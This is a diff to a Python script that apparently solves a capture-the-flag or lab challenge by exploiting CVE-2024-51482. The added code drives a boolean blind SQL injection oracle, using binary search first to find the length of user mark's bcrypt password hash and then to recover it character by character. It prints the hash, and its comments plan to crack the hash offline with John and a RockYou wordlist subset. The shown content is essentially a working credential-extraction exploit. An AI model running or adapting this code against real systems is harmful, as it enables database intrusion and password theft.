@@ -98,6 +98,47 @@ def main() -> None:
 
     print("CVE-2024-51482 boolean SQLi extracted the Web Flag: PASS")
 
+    # Recover the mark bcrypt hash through the same authenticated boolean oracle.
+    # The hash is cracked offline by John using the pinned RockYou-10 subset.
+    hash_expression = "(SELECT Password FROM Users WHERE Username='mark')"
+    low, high = 1, 128
+    while low < high:
+        middle = (low + high) // 2
+        status = boolean_status(f"LENGTH({hash_expression}) > {middle}")
+        if status == true_status:
+            low = middle + 1
+        elif status == false_status:
+            high = middle
+        else:
+            raise SystemExit(f"Unexpected SQLi hash-length oracle status: {status}")
+    hash_length = low
+    if hash_length != 60:
+        raise SystemExit(f"Unexpected mark bcrypt hash length: {hash_length}")
+
+    recovered = []
+    for position in range(1, hash_length + 1):
+        low, high = 33, 126
+        while low < high:
+            middle = (low + high) // 2
+            status = boolean_status(
+                f"ASCII(SUBSTRING({hash_expression},{position},1)) > {middle}"
+            )
+            if status == true_status:
+                low = middle + 1
+            elif status == false_status:
+                high = middle
+            else:
+                raise SystemExit(
+                    f"Unexpected SQLi bcrypt character oracle status at position {position}: {status}"
+                )
+        recovered.append(chr(low))
+
+    mark_hash = "".join(recovered)
+    if not mark_hash.startswith("$2y$10$") or len(mark_hash) != 60:
+        raise SystemExit(f"SQLi returned an invalid mark bcrypt hash: {mark_hash!r}")
+    print(f"MARK_BCRYPT_HASH={mark_hash}")
+    print("CVE-2024-51482 boolean SQLi extracted mark bcrypt hash: PASS")
+
 
 if __name__ == "__main__":
     main()
